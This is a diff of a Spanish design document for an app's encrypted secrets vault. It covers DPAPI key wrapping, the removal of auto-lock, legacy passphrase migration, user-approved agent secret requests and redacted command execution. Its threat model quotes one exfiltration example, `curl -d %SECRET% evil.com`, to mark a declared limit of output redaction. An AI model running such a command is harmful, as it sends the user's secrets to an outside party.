@@ -2,38 +2,40 @@
 
 Native Code incluye un vault de secretos por usuario: claves API, contraseñas,
 tokens y cadenas de conexión que los agentes (hilos y Bots) pueden usar **sin
-ver nunca su valor**. Los secretos se cifran en reposo con AES-256-GCM, la clave
-maestra se protege con DPAPI de Windows o con una passphrase maestra, y cada
-uso por un agente pasa por una aprobación explícita del usuario en un
-formulario nativo.
+ver nunca su valor**. En el uso normal el vault está **listo al abrir la app**:
+los secretos se cifran en reposo con AES-256-GCM y la clave maestra se protege
+con DPAPI de Windows para el usuario firmado. No hay pantalla de bloqueo ni
+passphrase que recordar en el día a día.
 
 - Motor: `crates/native-code-core/src/vault/` (crypto, tipos, fichero, servicio,
-  tools) y `crates/native-code-core/src/vault_bridge.rs` (capability efímera por
-  turno, mismo patrón que sandbox/browser/computer).
+  tools, guía) y `crates/native-code-core/src/vault_bridge.rs` (capability
+  efímera por turno, mismo patrón que sandbox/browser/computer).
 - UI: `crates/native-code-gpui/src/settings/pages/vault.rs` (Settings → Vault) y
-  `crates/native-code-gpui/src/vault_requests.rs` (formulario de solicitud).
-- Datos: `<data dir>/vault/vault.ncv` (sobre cifrado) y `settings.json`
-  (auto-bloqueo; no contiene secretos).
+  `crates/native-code-gpui/src/conversation/interaction.rs` (tarjeta nativa
+  inline para `vault_request` / preguntas secretas).
+- Datos: `<data dir>/vault/vault.ncv` (sobre cifrado). El antiguo
+  `settings.json` de auto-bloqueo se ignora y ya no se escribe.
 
 ## Modelo de amenaza
 
 **Protegemos contra:**
 
 - Lectura del fichero de datos por otro usuario del sistema o por malware que
-  corre como otro usuario: el payload viaja cifrado y la clave maestra wrapped
-  con DPAPI (ámbito usuario de Windows) o derivada de una passphrase que solo
-  el usuario conoce.
+  corre como otro usuario: el payload viaja cifrado y la clave maestra se envuelve
+  con DPAPI (ámbito usuario de Windows). Un vault legacy con passphrase sigue
+  cifrado con PBKDF2-HMAC-SHA256 + AES-GCM hasta que el usuario lo migra.
 - Manipulación del fichero en reposo: AES-256-GCM autentica ciphertext + nonce
   + cabecera (AAD); cualquier cambio falla la comprobación de integridad con un
   error accionable ("restore from a backup").
 - Exposición de secretos a los modelos: las tools de agente nunca devuelven
-  valores; `vault_list` solo metadatos, `vault_request` devuelve un handle, y
-  `vault_exec` inyecta el secreto en un comando y **redacta** cualquier
+  valores; `vault_list` solo devuelve metadatos, `vault_request` devuelve un
+  handle y `vault_exec` inyecta el secreto en un comando y **redacta** cualquier
   aparición del valor en la salida capturada.
-- Secretos en logs, transcripts o historial de shell: el valor nunca se escribe
-  en logs ni eventos; los campos de entrada son `set_secret(true)` (se excluye
-  del dibujado, accesibilidad y portapapeles salvo acción explícita), y los
-  buffers de texto plano se zeroizan al liberarlos (`zeroize`).
+- Secretos en logs, prompts, transcripts o historial de shell: el valor nunca se
+  escribe en logs, prompts ni eventos; el campo de la tarjeta es
+  `set_secret(true)` (se excluye del dibujado, accesibilidad y portapapeles),
+  los buffers de texto plano se zeroizan (`zeroize`) y la tarjeta limpia el
+  input en cuanto envía la decisión.
 - Uso de un handle por otra sesión o tras expirar: los handles viven solo en
   memoria, ligados a la sesión del turno, con TTL, y se revocan al terminar el
   turno (`Drop` del bridge) o con `vault_forget`.
@@ -41,13 +43,15 @@ formulario nativo.
 **No protegemos contra (límites declarados):**
 
 - Malware que corre **como el mismo usuario** y lee la memoria del proceso
-  mientras el vault está desbloqueado (DPAPI no ayuda contra el propio usuario;
-  la passphrase maestra tampoco si el atacante keyloggea). Mitigación:
-  auto-bloqueo por inactividad (5 min por defecto) y bloqueo manual.
+  mientras el vault está desbloqueado (DPAPI no ayuda contra el propio usuario).
+  Como el bloqueo manual y el auto-bloqueo se retiraron de la UI normal, el
+  vault permanece desbloqueado durante la sesión de la app; el límite es el
+  mismo que el de cualquier gestor de secretos que se desbloquea al iniciar
+  sesión en Windows.
 - Un agente ya aprobado que ejecute `vault_exec` con comandos maliciosos: el
-  comando corre con los permisos del usuario. La aprobación del formulario es
-  la barrera; el agente recibe salida redactada, pero el comando en sí es
-  arbitrario (igual que su herramienta Bash nativa).
+  comando corre con los permisos del usuario. La aprobación de la tarjeta es la
+  barrera; el agente recibe salida redactada, pero el comando en sí es arbitrario
+  (igual que su herramienta Bash nativa).
 - Extracción del secreto por el comando mismo (p. ej. `curl -d %SECRET%
   evil.com`): la redacción protege la salida devuelta al modelo, no la red. Es
   responsabilidad del usuario aprobar solo solicitudes legítimas.
@@ -60,7 +64,7 @@ Sobre JSON versionado (`format: "native-code-vault"`, `version: 1`):
 
 | Campo | Contenido |
 | --- | --- |
-| `header` (en claro) | `format`, `version`, `key_mode` (`dpapi`/`passphrase`), `kdf` (salt + iteraciones, solo passphrase), `wrapped_key` (clave maestra envuelta, base64) |
+| `header` (en claro) | `format`, `version`, `key_mode` (`dpapi`/`passphrase`), `kdf` (salt + iteraciones, solo legacy passphrase), `wrapped_key` (clave maestra envuelta, base64) |
 | `payload` | `nonce` (96 bits aleatorios, **uno nuevo por escritura**) + `data` (AES-256-GCM del JSON de entradas; el tag va anexo) |
 
 - **AES-256-GCM** (`aes-gcm` 0.11) con nonce de 96 bits generado aleatoriamente
@@ -69,50 +73,87 @@ Sobre JSON versionado (`format: "native-code-vault"`, `version: 1`):
   de modo que manipular `key_mode`, `kdf` o `wrapped_key` también rompe el tag.
 - **Clave maestra**: 256 bits aleatorios. En modo DPAPI se envuelve con
   `CryptProtectData` (ámbito usuario, `CRYPTPROTECT_UI_FORBIDDEN`); en modo
-  passphrase se deriva un KEK con **PBKDF2-HMAC-SHA256 (600 000 iteraciones,
-  salt aleatorio de 16 bytes)** y se envuelve la clave maestra con AES-256-GCM
-  (AAD propio que liga el wrap a la cabecera).
+  passphrase legacy se deriva un KEK con **PBKDF2-HMAC-SHA256 (600 000
+  iteraciones, salt aleatorio de 16 bytes)** y se envuelve la clave maestra con
+  AES-256-GCM (AAD propio que liga el wrap a la cabecera).
 - **Escritura atómica**: temporal en el mismo directorio + `sync_all` + rename;
   en Unix el fichero se crea `0600`; en Windows hereda las ACL del perfil del
   usuario (la misma postura que el resto del data dir de la app).
 - **Detección de manipulación**: cualquier fallo de tag se reporta como error de
   integridad accionable; el fichero corrupto **no se sobrescribe**.
 - **Versionado/migración**: `version` en cabecera y payload; las versiones
-  futuras se rechazan con "Update Native Code" y el formato deja ganchos de
-  migración (`VERSION`, `check_supported`). Los exports usan
-  `format: "native-code-vault-export"` con el mismo sobre.
+  futuras se rechazan con "Update Native Code". Los exports/backups usan el
+  mismo sobre cifrado.
 - **Zeroización**: `MasterKey` envuelve la clave en `Zeroizing`; los valores de
-  las entradas se guardan como `Zeroizing<String>`; al bloquear se drops todo el
-  estado desbloqueado (clave, entradas, handles efímeros). `Debug` de `Entry` /
-  `Payload` redacta el valor.
+  las entradas son `Zeroizing<String>`; al descartar el estado se liberan clave,
+  entradas y handles. `Debug` de `Entry` / `Payload` redacta el valor.
 
-## Bloqueo y auto-bloqueo
+## Arranque listo y migración legacy
 
-- El vault arranca **bloqueado** en cada ejecución de la app; desbloquear en
-  modo DPAPI es un clic (sin passphrase), en modo passphrase requiere la
-  passphrase maestra.
-- **Auto-bloqueo por inactividad**: `auto_lock_minutes` (defecto 5; 0 = off;
-  editable en Settings → Vault). Se comprueba en cada operación que toca
-  secretos (`tick()` perezoso) y en el temporizador de la UI. Al bloquear se
-  zeroiza la clave maestra, las entradas descifradas y los handles, y se deniegan
-  las solicitudes pendientes.
-- Cambio de passphrase: re-envuelve la **misma** clave maestra (los datos no se
-  re-cifran) tras verificar la passphrase actual.
+- `vault::init_global` corre al arrancar la app. En Windows:
+  - si no existe vault, se crea uno vacío con `KeyMode::Dpapi` y queda
+    desbloqueado;
+  - si existe un vault DPAPI, `VaultService::start` lo desenvuelve y descifra
+    inmediatamente; cualquier consumidor (Settings, Email, Connectors/Composio,
+    bridges de agentes) lo encuentra listo sin pasos manuales;
+  - si existe un vault legacy con passphrase, **no se reescribe en silencio**:
+    queda bloqueado con `migration_required = true` y Settings → Vault muestra
+    una única tarjeta de migración.
+- **Migración no destructiva**: el usuario introduce la passphrase actual una
+  sola vez en esa tarjeta (`migrate_passphrase_to_dpapi`). El servicio verifica
+  passphrase + payload, construye y re-verifica un sobre nuevo con la **misma**
+  clave maestra y los mismos datos re-envueltos con DPAPI, guarda el sobre
+  original cifrado en `vault.ncv.passphrase.bak` y solo entonces reemplaza
+  atómicamente `vault.ncv`. Una passphrase incorrecta o un fallo de escritura
+  deja el fichero original intacto. Tras migrar, el siguiente arranque
+  auto-desbloquea sin prompt.
+- **Auto-lock eliminado de la UI normal**: `DEFAULT_AUTO_LOCK_MINUTES = 0`,
+  `tick()` es no-op y `set_auto_lock_minutes` se conserva como no-op de
+  compatibilidad; el antiguo `settings.json` se ignora. `lock()`/`unlock()`
+  siguen existiendo solo para pruebas internas y compatibilidad del motor.
+- En plataformas sin Windows, DPAPI devuelve un error accionable y no se crea un
+  vault automáticamente (el modo passphrase legacy sigue disponible en core).
 
 ## Configuración en la app
 
-Settings → Vault (`settings/pages/vault.rs`):
+Settings → Vault (`settings/pages/vault.rs`) queda reducido a lo esencial:
 
-- Estado de seguridad: modo de clave, nº de entradas, ruta del fichero, aviso de
-  integridad, auto-bloqueo y botón "Lock now".
-- Alta/edición/borrado de entradas (nombre, tipo, valor enmascarado, notas,
-  etiquetas, ámbito global/proyecto, timestamps y último uso).
-- Búsqueda y filtrado por tipo/ámbito; **listado sin valores**.
-- Revelar/copiar solo tras confirmación explícita del usuario.
-- Generador de contraseñas (longitud 8-128, clases, evita ambiguos).
-- Import/export cifrado opcional: con passphrase (portable, PBKDF2 + AES-GCM) o
-  sin ella (clave del export envuelta con DPAPI, solo este usuario/equipo).
-- Toggle "Offer vault tools to agents" (`preferences.vault_enabled`).
+- estado compacto: **Ready · DPAPI**, número de entradas y ruta del fichero;
+- toggle "Offer vault tools to agents" (`preferences.vault_enabled`);
+- búsqueda simple sobre nombre/notas/tags;
+- alta directa (nombre, tipo, valor enmascarado; notas y tags opcionales) que
+  cifra el valor antes de escribirlo;
+- lista sin valores con borrado y confirmación inline;
+- tarjeta de migración puntual solo si el vault es legacy passphrase.
+
+No hay bloqueo/desbloqueo manual, passphrase, auto-lock, TTL, handles,
+revelar/copiar, generador, cambio de passphrase ni export/import en la UI
+principal. Las APIs de core para generador/export/import/rewrap se mantienen
+para compatibilidad y tests.
+
+## Tarjeta inline de solicitud de secreto
+
+Cuando un agente llama a `vault_request` (o a `ask_user` con una única pregunta
+`type: "secret"`), la conversación muestra una tarjeta nativa inline anclada
+sobre el composer, dentro de la conversación del hilo o Bot que pidió el
+secreto (`conversation/interaction.rs`, sondeada en background por
+`Conversation`). Nunca es una pantalla aislada ni texto plano.
+
+- Muestra nombre, tipo, descripción y motivo; el usuario puede:
+  - pegar un valor enmascarado en **New secret** (se guarda cifrado en el vault);
+  - elegir **Use existing** y seleccionar una entrada ya guardada sin volver a
+    escribir el secreto.
+- `Deny` / `Escape` deniegan limpiamente; el timeout del agente (300 s por
+  defecto, máx. 900) devuelve un error limpio; la solicitud expirada se retira
+  sola. La cola se ordena por llegada y muestra `1 of N` cuando hay varias.
+- El agente recibe por `RequestOutcome` solo `{status, handle, expires_ms,
+  entry_id, name, kind, env_name, saved}`; nunca el valor. Un handle de entrada
+  existente apunta a esa entrada (sin duplicarla); uno nuevo guarda el secreto y
+  apunta a la entrada creada. `vault_exec` inyecta el valor como variable de
+  entorno o fichero temporal y redacta la salida.
+- La tarjeta no expone TTL ni handles en la UI: el TTL sugerido se usa
+  internamente y los handles se revocan al terminar el turno o con
+  `vault_forget`.
 
 ## Herramientas para agentes
 
@@ -124,17 +165,18 @@ Browser/Computer/Sandbox. Los menús de hilo y de Bot la listan automáticamente
 | Tool | Qué hace | ¿Devuelve valores? |
 | --- | --- | --- |
 | `vault_docs` | Guía de uso para el agente | no |
-| `vault_status` | Estado: inicializado/bloqueado, modo de clave, contadores, auto-bloqueo | no |
+| `vault_status` | Estado: inicializado/listo, `migration_required`, modo de clave, contadores | no |
 | `vault_list {query?, kind?, project?}` | Metadatos de entradas (nombre, tipo, ámbito, etiquetas, último uso, longitud) | **no** |
-| `vault_request {name, kind, reason, description?, scope?, ttl_seconds?, env_name?, wait_seconds?}` | Abre el formulario nativo (nombre/tipo/descripción/motivo prellenados, campo enmascarado, medidor de fuerza, Denegar / Guardar y permitir uso) y **espera** la respuesta del usuario (defecto 300 s, máx 900) | **no**: devuelve `handle`, `expires_ms`, `env_name`, `saved` |
+| `vault_request {name, kind, reason, description?, scope?, ttl_seconds?, env_name?, wait_seconds?}` | Abre la tarjeta inline (valor enmascarado o entrada existente) y **espera** la respuesta del usuario | **no**: devuelve `handle`, `expires_ms`, `entry_id`, `saved` |
 | `vault_exec {handle, command, mode?, env_name?, cwd?, timeout_seconds?}` | Ejecuta un comando con el secreto inyectado como variable de entorno (`env`) o fichero temporal borrado después (`file`, variable `VAULT_SECRET_FILE`); salida acotada (64 KiB por stream) y **redactada** (`[redacted]`) | **no** |
 | `vault_forget {handle}` | Revoca un handle | no |
 
-Flujo: `vault_status` → `vault_list` → `vault_request` (el usuario approve/deny
-en el formulario nativo de `vault_requests.rs`) → `vault_exec` con el handle →
-`vault_forget`. Si el vault está bloqueado, `vault_request` falla rápido con un
-error accionable en lugar de colgar el turno. Los handles expiran por TTL, se
-revocan al acabar el turno y mueren con el proceso (no se persisten).
+Flujo: `vault_status` → `vault_list` → `vault_request` (el usuario aprueba o
+deniega en la tarjeta inline) → `vault_exec` con el handle → `vault_forget`.
+Si el vault no está disponible (p. ej. migración legacy pendiente),
+`vault_request` falla rápido con un error accionable en lugar de colgar el
+turno. Los handles expiran por TTL, se revocan al acabar el turno y mueren con
+el proceso (no se persisten).
 
 ## CLI y MCP por turno
 
@@ -152,7 +194,7 @@ línea acotadas a 4 MiB, máx. 16 conexiones. El provider recibe
 entorno (a diferencia de sandbox, el vault nunca se abre en un proceso CLI
 suelto, para no repartir la clave maestra fuera de la app).
 
-## Integración con proveedores
+## Integración con proveedores y Bots
 
 - **Claude**: `--mcp-config` con `native_code_vault`, `--allowedTools
   mcp__native_code_vault` e instrucciones en `--append-system-prompt`.
@@ -160,8 +202,11 @@ suelto, para no repartir la clave maestra fuera de la app).
   en `developerInstructions`.
 - **ACP** (Cursor, Grok, fx, Mistral Vibe…): `acp_servers()` en
   `session/new`/`load`/`resume`.
-- **OMP, Pi, OpenCode y ACP reanudados sin `mcpServers`**: `cli_hint` anteponido
+- **OMP, Pi, OpenCode y ACP reanudados sin `mcpServers`**: `cli_hint` antepuesto
   al prompt con la referencia al CLI.
+- **Bots**: los chats de Bot son sesiones foreground con el mismo bridge; sus
+  instrucciones (`mono::instructions`) dirigen los secretos a `vault_request` o
+  a una pregunta `type: "secret"` y nunca a texto plano.
 - El bridge solo arranca si la capacidad efectiva `vault` está activa y no es
   un turno `text_only`/`raw_native_command` (`runtime.rs`).
 
@@ -169,24 +214,35 @@ suelto, para no repartir la clave maestra fuera de la app).
 
 - Tests unitarios por módulo (crypto: round-trip, manipulación, nonce único,
   passphrase incorrecta, DPAPI; tipos: AAD de cabecera, versiones, vistas sin
-  valor; fichero: atomicidad, permisos, corrupción; servicio y tools en
-  `vault/integration_tests.rs`: ciclo de vida, auto-bloqueo, flujo de solicitud
-  aprobado/denegado/expirado, redacción en `vault_exec`, aislamiento por sesión,
-  export/import, generador).
+  valor; fichero: atomicidad, permisos, corrupción).
+- `vault/integration_tests.rs`: ciclo de vida/CRUD, ausencia de auto-lock,
+  fichero sin secretos en claro, manipulación, flujo aprobado/denegado/expirado,
+  redacción en `vault_exec`, aislamiento por sesión, **aprobar una entrada
+  existente sin duplicarla**, **DPAPI listo al arrancar + migración passphrase no
+  destructiva con backup cifrado y auto-desbloqueo posterior**, export/import y
+  generador.
+- `connectors/service.rs`: compatibilidad de consumidores (Composio guarda y lee
+  su API key del vault; test Windows de auto-desbloqueo DPAPI tras reinicio).
+- `conversation/interaction.rs` (GPUI): la tarjeta de pregunta devuelve la
+  respuesta al agente esperando; confirmación de un clic y cancelación; la
+  tarjeta de secreto guarda un valor nuevo o usa una entrada existente, limpia
+  el input y nunca devuelve el valor.
 - Tests del bridge (`vault_bridge.rs`): token/sesión incorrectos, inyección de
   `cwd` por defecto, MCP `tools/list`/`tools/call`, hints efímeros.
 - Resultados reales y comandos en [`VERIFICATION.md`](VERIFICATION.md)
-  (sección «Vault cifrado nativo»).
+  (sección «Vault simple e interacción nativa (2026-12-22)»).
 
 ## Límites conocidos
 
 - DPAPI solo existe en Windows; en otras plataformas el modo DPAPI devuelve un
-  error accionable y queda la passphrase maestra.
+  error accionable y no se crea vault automáticamente.
 - La redacción de `vault_exec` sustituye ocurrencias literales del valor en la
   salida; no cubre transformaciones (base64, hashing) que el comando haga por
   su cuenta.
 - El secreto existe en el entorno del proceso hijo durante `vault_exec` (es la
   propia inyección); las copias del padre se zeroizan al liberarse.
 - Los handles no sobreviven a reinicios de la app (decisión deliberada).
+- La migración legacy conserva `vault.ncv.passphrase.bak` (cifrado con la
+  passphrase antigua); el usuario puede borrarlo cuando confirme la migración.
 - Sin CI en GitHub: la verificación es local (`npm run check`) y con el hook
   pre-push, como el resto del repo.
